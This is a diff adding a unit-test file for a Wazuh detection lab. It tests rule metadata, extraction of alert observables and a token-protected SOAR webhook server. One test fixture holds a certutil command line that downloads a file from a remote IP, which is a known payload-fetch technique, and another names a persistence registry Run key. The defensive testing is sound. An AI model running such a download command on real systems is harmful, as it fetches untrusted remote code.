@@ -1,0 +1,156 @@
+import importlib.util
+import json
+from http.server import ThreadingHTTPServer
+from pathlib import Path
+import tempfile
+import threading
+import unittest
+import urllib.error
+import urllib.request
+import xml.etree.ElementTree as ET
+
+
+LAB_DIR = Path(__file__).resolve().parents[1]
+INTERM_DIR = LAB_DIR.parent / "intermediate-lab"
+
+
+def _load_module(name, path):
+    spec = importlib.util.spec_from_file_location(name, str(path))
+    mod = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(mod)
+    return mod
+
+
+class TestRulesHygiene(unittest.TestCase):
+    def test_rules_have_unique_ids_and_mitre_metadata(self):
+        seen_ids = set()
+        for rule_file in (
+            INTERM_DIR / "wazuh" / "rules" / "intermediate_rules.xml",
+            LAB_DIR / "wazuh" / "rules" / "advanced_rules.xml",
+        ):
+            root = ET.fromstring(f"<root>{rule_file.read_text(encoding='utf-8')}</root>")
+            rules = root.findall(".//rule")
+            self.assertGreater(len(rules), 0, f"No rules in {rule_file}")
+            for rule in rules:
+                rid = rule.attrib.get("id")
+                self.assertTrue(rid and rid.isdigit(), f"Invalid rule id in {rule_file}: {rid}")
+                self.assertNotIn(rid, seen_ids, f"Duplicate rule id {rid}")
+                seen_ids.add(rid)
+                desc = rule.findtext("description")
+                self.assertTrue(desc and desc.strip(), f"Missing description on rule {rid}")
+                mitre_ids = [el.text.strip() for el in rule.findall("./mitre/id") if el.text]
+                self.assertGreater(len(mitre_ids), 0, f"Missing MITRE ID on rule {rid}")
+
+
+class TestWebhookNormalization(unittest.TestCase):
+    @classmethod
+    def setUpClass(cls):
+        cls.webhook = _load_module(
+            "custom_webhook",
+            LAB_DIR / "wazuh" / "integrations" / "custom-webhook.py",
+        )
+
+    def test_windows_sysmon_network_and_hash_extraction(self):
+        alert = {
+            "id": "1700000000.1",
+            "timestamp": "2026-12-08T00:00:00+0000",
+            "rule": {"id": "100332", "level": 12, "description": "Sysmon IOC IP", "mitre": {"id": ["T1071"]}},
+            "agent": {"id": "003", "name": "win11-vm", "ip": "192.168.1.40"},
+            "data": {
+                "win": {
+                    "eventdata": {
+                        "image": r"C:\Windows\System32\certutil.exe",
+                        "commandLine": "certutil.exe -urlcache -split -f http://198.51.100.42/test.bin",
+                        "sourceIp": "192.168.1.40",
+                        "destinationIp": "198.51.100.42",
+                        "hashes": "SHA256=ABCDEF0123,MD5=123456",
+                    }
+                }
+            },
+        }
+        payload = self.webhook.build_payload(alert)
+        self.assertEqual(payload["severity"], "critical")
+        self.assertEqual(payload["observables"]["ips"], ["192.168.1.40", "198.51.100.42"])
+        self.assertEqual(payload["observables"]["hashes"]["sha256_after"], "ABCDEF0123")
+        self.assertEqual(payload["observables"]["hashes"]["md5_after"], "123456")
+        self.assertEqual(payload["observables"]["path"], r"C:\Windows\System32\certutil.exe")
+        self.assertIn("-urlcache", payload["observables"]["command_line"])
+
+    def test_linux_fim_and_registry_key_extraction(self):
+        alert = {
+            "id": "1700000000.2",
+            "rule": {"id": "100301", "level": 14, "description": "Hash IOC"},
+            "agent": {"id": "001", "name": "wazuh-adv-target"},
+            "syscheck": {
+                "path": "/tmp/adv_ioc_payload.sh",
+                "sha256_after": "f7936021484a35e31dbf29940bbed4aec32c754add1f4cf6ac7e06427e561512",
+            },
+            "data": {
+                "win": {
+                    "eventdata": {
+                        "targetObject": r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run\Test"
+                    }
+                }
+            },
+        }
+        payload = self.webhook.build_payload(alert)
+        self.assertEqual(payload["severity"], "critical")
+        self.assertEqual(payload["observables"]["path"], "/tmp/adv_ioc_payload.sh")
+        self.assertIn("sha256_after", payload["observables"]["hashes"])
+        self.assertIn("Run\\Test", payload["observables"]["registry_key"])
+
+
+class TestSoarWebhookServer(unittest.TestCase):
+    def test_auth_security_headers_and_rotation(self):
+        soar = _load_module("soar_server", LAB_DIR / "soar-webhook" / "server.py")
+        with tempfile.TemporaryDirectory() as td:
+            log_file = Path(td) / "webhooks.jsonl"
+            soar.LOG_PATH = log_file
+            soar.TOKEN = "unit-test-secret-token"
+            soar.MAX_LOG_BYTES = 220
+
+            server = ThreadingHTTPServer(("127.0.0.1", 0), soar.Handler)
+            port = server.server_address[1]
+            thread = threading.Thread(target=server.serve_forever, daemon=True)
+            thread.start()
+            try:
+                base = f"http://127.0.0.1:{port}"
+                opener = urllib.request.build_opener(urllib.request.ProxyHandler({}))
+                with opener.open(f"{base}/health", timeout=3) as resp:
+                    self.assertEqual(resp.status, 200)
+                    self.assertEqual(resp.headers.get("X-Content-Type-Options"), "nosniff")
+                    self.assertEqual(resp.headers.get("Cache-Control"), "no-store")
+
+                unauth_req = urllib.request.Request(
+                    f"{base}/alerts",
+                    data=b'{"rule":{"id":"100301"}}',
+                    headers={"Content-Type": "application/json", "Authorization": "Bearer wrong"},
+                    method="POST",
+                )
+                with self.assertRaises(urllib.error.HTTPError) as ctx:
+                    opener.open(unauth_req, timeout=3)
+                self.assertEqual(ctx.exception.code, 401)
+                ctx.exception.close()
+
+                for idx in range(3):
+                    ok_req = urllib.request.Request(
+                        f"{base}/alerts",
+                        data=json.dumps({"seq": idx, "msg": "x" * 60}).encode("utf-8"),
+                        headers={
+                            "Content-Type": "application/json",
+                            "Authorization": "Bearer unit-test-secret-token",
+                        },
+                        method="POST",
+                    )
+                    with opener.open(ok_req, timeout=3) as resp:
+                        self.assertEqual(resp.status, 202)
+
+                self.assertTrue(log_file.exists())
+                self.assertTrue(Path(f"{log_file}.1").exists(), "Expected size-based JSONL rotation")
+            finally:
+                server.shutdown()
+                server.server_close()
+
+
+if __name__ == "__main__":
+    unittest.main()
